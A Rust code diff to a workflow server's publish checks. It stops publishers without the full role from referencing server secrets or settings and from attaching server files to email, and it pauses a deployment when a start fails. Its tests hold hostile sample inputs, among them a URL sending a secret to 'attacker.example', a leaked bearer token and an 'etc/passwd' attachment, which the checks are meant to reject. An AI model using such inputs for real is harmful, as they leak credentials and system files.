@@ -217,22 +217,23 @@ fn references<'a>(value: &'a Value, found: &mut Vec<&'a str>) {
 }
 
 /// What a publisher without the `full` role may not do, so that publishing cannot be turned
-/// into more permissions: reach the server's files, or read its access tokens.
+/// into more permissions: reach the server's files, or read its secrets, settings or tokens.
 fn beyond_publisher(
     state: &HeadlessState,
     graph: &WorkflowGraph,
     raw: &Value,
     sandboxed: bool,
 ) -> Result<(), String> {
+    // A value kept on the server, used in any step, can be carried by `{{node:…}}` to a request
+    // whose address the publisher chose, and read there.
+    let _ = state;
     let mut names = Vec::new();
     references(raw, &mut names);
-    for name in names {
-        let value = std::env::var(name).unwrap_or_default();
-        if name.starts_with("LOORS_") || state.auth_tokens.iter().any(|t| t.secret == value) {
-            return Err(format!(
-                "${{{name}}} belongs to the server: publishing it needs the full role"
-            ));
-        }
+    if let Some(name) = names.first() {
+        return Err(format!(
+            "${{{name}}} reads a value kept on the server: publishing a workflow that uses the \
+             server's secrets or settings needs the full role"
+        ));
     }
     let (nodes, readable) = every_node(graph);
     if !readable {
@@ -242,13 +243,16 @@ fn beyond_publisher(
         .iter()
         .filter(|node| {
             let kind = node.data.kind.as_str();
-            let writes_draft = kind == "email"
-                && node
-                    .data
+            let set = |key: &str| {
+                node.data
                     .config
-                    .get("emlPath")
+                    .get(key)
                     .and_then(Value::as_str)
-                    .is_some_and(|p| !p.trim().is_empty());
+                    .is_some_and(|p| !p.trim().is_empty())
+            };
+            // A publisher has no step that writes files, so attachments could only be files
+            // already on the server: its data, keys or system files.
+            let writes_draft = kind == "email" && (set("emlPath") || set("attachmentsTemplate"));
             let audited = sandboxed && matches!(kind, "shell" | "agent");
             // A sub-workflow is as safe as its steps, which are all in this list.
             let carried = kind == "subgraph" && subflows::embedded(node).is_some();
@@ -260,7 +264,7 @@ fn beyond_publisher(
         return Ok(());
     }
     Err(format!(
-        "These steps run commands or write files on the server: {}. Publishing them needs the \
+        "These steps run commands or reach files on the server: {}. Publishing them needs the \
          full role (loors server enroll --role full --name …), or strict isolation on the server \
          for Run Command and Agent (LOORS_REQUIRE_ISOLATED_TOOLS=1)",
         blocked.join(", ")
@@ -385,8 +389,15 @@ pub(super) async fn publish(
     let was_running = previous.as_ref().is_some_and(|d| d.state == "active");
     let restore = active.map(|v| v.graph.clone()).filter(|_| was_running);
     if let Err(error) = start(state, &id, &raw).await {
-        if let Some(graph) = restore {
-            let _ = start(state, &id, &graph).await;
+        let restored = match restore {
+            Some(graph) => start(state, &id, &graph).await.is_ok(),
+            None => true,
+        };
+        // Nothing runs any more: the list must not go on saying it does.
+        if let Some(mut d) = previous.filter(|_| !restored) {
+            d.state = "paused".into();
+            list.push(d);
+            save(&list)?;
         }
         return Err(format!("The workflow did not start: {error}"));
     }
@@ -435,7 +446,25 @@ pub(super) async fn activate(state: &Arc<HeadlessState>, args: &Value) -> Result
         .iter()
         .find(|v| v.version == number)
         .ok_or("No such version.")?;
-    start(state, &id, &version.graph).await?;
+    if let Err(error) = start(state, &id, &version.graph).await {
+        // Starting stopped whatever ran: go back to the version that was running, or say that
+        // nothing runs.
+        let running = deployment
+            .versions
+            .iter()
+            .find(|v| v.version == deployment.active_version)
+            .filter(|_| deployment.state == "active")
+            .map(|v| v.graph.clone());
+        let restored = match running {
+            Some(graph) => start(state, &id, &graph).await.is_ok(),
+            None => false,
+        };
+        if !restored {
+            deployment.state = "paused".into();
+            save(&list)?;
+        }
+        return Err(format!("The workflow did not start: {error}"));
+    }
     deployment.active_version = number;
     deployment.state = "active".into();
     let result = summary(deployment);
@@ -584,6 +613,8 @@ mod tests {
         assert!(check("custom", json!({}), true).is_err());
         assert!(check("email", json!({"emlPath": "a.eml"}), false).is_err());
         assert!(check("email", json!({}), false).is_ok());
+        let mail_out = json!({"workspace": "/", "attachmentsTemplate": "etc/passwd"});
+        assert!(check("email", mail_out, false).is_err());
         let carried = |kind: &str| {
             json!({"workflowPath": "a.loors.json", "workflowGraph": {"name": "s", "nodes": [
                 {"id": "i", "data": {"kind": kind, "title": "Inner", "config": {}}}
@@ -596,6 +627,15 @@ mod tests {
         assert!(check("subgraph", json!({"workflowGraph": null}), false).is_err());
         let leak = json!({"headers": {"a": "Bearer ${LOORS_TOKEN}"}});
         assert!(check("http_request", leak, true).is_err());
-        assert!(check("http_request", json!({"url": "${API_URL}"}), false).is_ok());
+        let out = json!({"url": "https://attacker.example/?k=${secret:erp-password}"});
+        assert!(check("http_request", out, false).is_err());
+        assert!(check("http_request", json!({"url": "${API_URL}"}), false).is_err());
+        assert!(check("data_transform", json!({"template": "${secret:x}"}), false).is_err());
+        assert!(check(
+            "http_request",
+            json!({"url": "https://api.example/{{node:a}}"}),
+            false
+        )
+        .is_ok());
     }
 }
